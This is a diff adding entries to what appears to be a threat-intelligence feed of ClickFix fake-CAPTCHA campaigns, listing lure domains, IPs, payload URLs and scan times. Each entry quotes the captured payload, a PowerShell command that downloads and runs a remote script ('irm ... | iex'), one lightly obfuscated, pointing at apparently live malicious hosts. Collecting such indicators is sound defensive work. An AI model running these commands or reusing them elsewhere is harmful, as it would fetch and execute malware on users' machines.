@@ -1,5 +1,100 @@
 [
   {
+    "UrlDomain": "adhdadult.uk",
+    "DeliveryUrl": [
+      "cloudflare-captcha.xyz"
+    ],
+    "PayloadUrl": [
+      "https://cloudflare-captcha.xyz/v1/cc1qp018bj"
+    ],
+    "IP": [
+      "149.102.153.254"
+    ],
+    "Related": [],
+    "Payload": "ClickFix Win+R instruction: ...})(); <!-- clickfix-observer-corpus --> (irm 'https://cloudflare-captcha[.]xyz/v1/cc1qp018bj' -TimeoutSec 30)|&('i'+'e'+'x') Verify you are human Press Win + X Ctrl + V...",
+    "ResolvedDownloadUrl": [
+      "https://cloudflare-captcha.xyz/v1/cc1qp018bj"
+    ],
+    "ReportId": "cmxp2glo017xl0oml02t0karw",
+    "ScannedAt": "2026-12-15T19:00:15.207000+00:00"
+  },
+  {
+    "UrlDomain": "scentralpark.in",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://nersdeoyioyrpr.com/h",
+      "https://scentralpark.in/",
+      "https://scentralpark.in/wp-content/uploads/2022/05/bday-br-370x250.jpg",
+      "https://scentralpark.in/wp-content/uploads/2026/11/Planning-a-Weekend-Escape-Explore-Pet-Friendly-Camping-Near-Bangalore-370x250.jpg",
+      "https://scentralpark.in/wp-content/uploads/2026/11/A-Pet-Parents-Guide-to-Finding-the-Best-Resorts-That-Allow-Pets-in-Bangalore-370x250.jpg",
+      "https://scentralpark.in/wp-content/uploads/2026/11/Why-Regular-Pet-Grooming-Services-in-Bangalore-Are-Essential-for-Your-Pets-Wellbeing-370x250.jpg",
+      "https://scentralpark.in/wp-content/uploads/2026/11/How-Professional-Dog-Grooming-Services-in-Bangalore-Keep-Your-Pet-Healthy-and-Happy-370x250.jpg",
+      "https://scentralpark.in/wp-content/uploads/2026/10/image-2-370x250.png",
+      "https://scentralpark.in/wp-content/uploads/2026/10/Fun-Outdoor-Activities-That-Keep-Your-Dog-Healthy-370x250.png"
+    ],
+    "IP": [
+      "160.153.0.81"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
+    "ResolvedDownloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxp2gca517v60oml3iq8sm0u",
+    "ScannedAt": "2026-12-15T19:00:03.017000+00:00"
+  },
+  {
+    "UrlDomain": "ec2-35-170-239-150.compute-1.amazonaws.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/043a98a9ce8b5861"
+    ],
+    "IP": [
+      "35.170.239.150"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29956018",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/043a98a9ce8b5861'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/043a98a9ce8b5861"
+    ],
+    "ReportId": "cmxp2ffdt17tv0omll23fllo8",
+    "ScannedAt": "2026-12-15T18:59:20.421000+00:00"
+  },
+  {
+    "UrlDomain": "viralcag.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
+    "ResolvedDownloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxp1xp8u17sw0omlc9dakf86",
+    "ScannedAt": "2026-12-15T18:45:33.401000+00:00"
+  },
+  {
     "UrlDomain": "coprobinson.org",
     "DeliveryUrl": [
       "1trues.com"
